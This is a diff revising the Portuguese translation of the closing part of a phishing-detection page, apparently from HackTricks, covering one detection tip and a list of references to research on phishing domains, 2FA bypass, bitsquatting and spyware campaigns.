-- Execute crawlers com fingerprints semelhantes aos de dispositivos móveis e JS habilitado para revelar conteúdo oculto.
+- Execute rastreadores com características semelhantes às de dispositivos móveis e JavaScript ativado para revelar conteúdo restrito.
 - Gere alertas para respostas 500 suspeitas após `POST /detect` em domínios recém-registrados.
 
 ## <span class="translation-source-anchor" id="references"></span>Referências
 
-- [1] [Gerando variações de domínio usadas em phishing (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
-- [2] [Encontrando phishing: ferramentas e técnicas (0xPatrik)](https://0xpatrik.com/phishing-domains/)
-- [3] [Roubar credenciais e contornar 2FA usando noVNC (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
-- [4] [Robando sesiones y bypasseando 2FA con EvilnoVNC (darkbyte.net)](https://darkbyte.net/robando-sesiones-y-bypasseando-2fa-con-evilnovnc/)
-- [5] [Como instalar e configurar DKIM com Postfix no Debian Wheezy (DigitalOcean)](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy)
-- [6] [Relatório Global de Resposta a Incidentes Unit 42 de 2025 – Edição sobre engenharia social](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
-- [7] [Silent Smishing – infraestrutura de phishing restrita a dispositivos móveis e heurísticas (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
-- [8] [A próxima fronteira dos ataques de montagem em tempo de execução: aproveitando LLMs para gerar JavaScript de phishing em tempo real](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
-- [9] [Impersonação, sequestro de cliques e TDS: por dentro de um ecossistema de distribuição de malware](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
-- [10] [Bitsquatting Windows.com (Remy Hax)](https://remyhax.xyz/posts/bitsquatting-windows/)
-- [11] [Sequestro do tráfego para windows.com da Microsoft usando bitflipping (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
+- [1] [Geração de variações de domínio usadas em phishing (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
+- [2] [Como encontrar phishing: ferramentas e técnicas (0xPatrik)](https://0xpatrik.com/phishing-domains/)
+- [3] [Roubo de credenciais e bypass da 2FA usando noVNC (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
+- [4] [Roubo de sessões e contorno da 2FA com EvilnoVNC (darkbyte.net)](https://darkbyte.net/robando-sesiones-y-bypasseando-2fa-con-evilnovnc/)
+- [5] [Como instalar e configurar o DKIM com Postfix no Debian Wheezy (DigitalOcean)](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy)
+- [6] [Relatório global de resposta a incidentes Unit 42 de 2025 – edição sobre engenharia social](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
+- [7] [Smishing silencioso – infraestrutura de phishing direcionada a dispositivos móveis e heurísticas (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
+- [8] [A nova fronteira dos ataques de montagem em tempo de execução: usando LLMs para gerar JavaScript de phishing em tempo real](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
+- [9] [Falsificação de identidade, sequestro de cliques e TDS: por dentro de um ecossistema de distribuição de malware](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
+- [10] [Bitsquatting do Windows.com (Remy Hax)](https://remyhax.xyz/posts/bitsquatting-windows/)
+- [11] [Sequestro do tráfego para o windows.com da Microsoft com inversão de bits (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
 - [12] [Amor? Na verdade: aplicativo de namoro falso usado como isca em campanha direcionada de spyware no Paquistão](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
 - [13] [IoCs e amostras do ESET GhostChat](https://github.com/eset/malware-ioc/tree/master/ghostchat)
-- [14] [Expondo a AdFection: como a Discover-Tech transformou anúncios direcionados em um canal para spyware mercenário de clique zero](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
+- [14] [Expondo o AdFection: como a Discover-Tech transformou anúncios direcionados em um canal para spyware mercenário sem necessidade de interação](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
 
 {{#include ../../banners/hacktricks-training.md}}
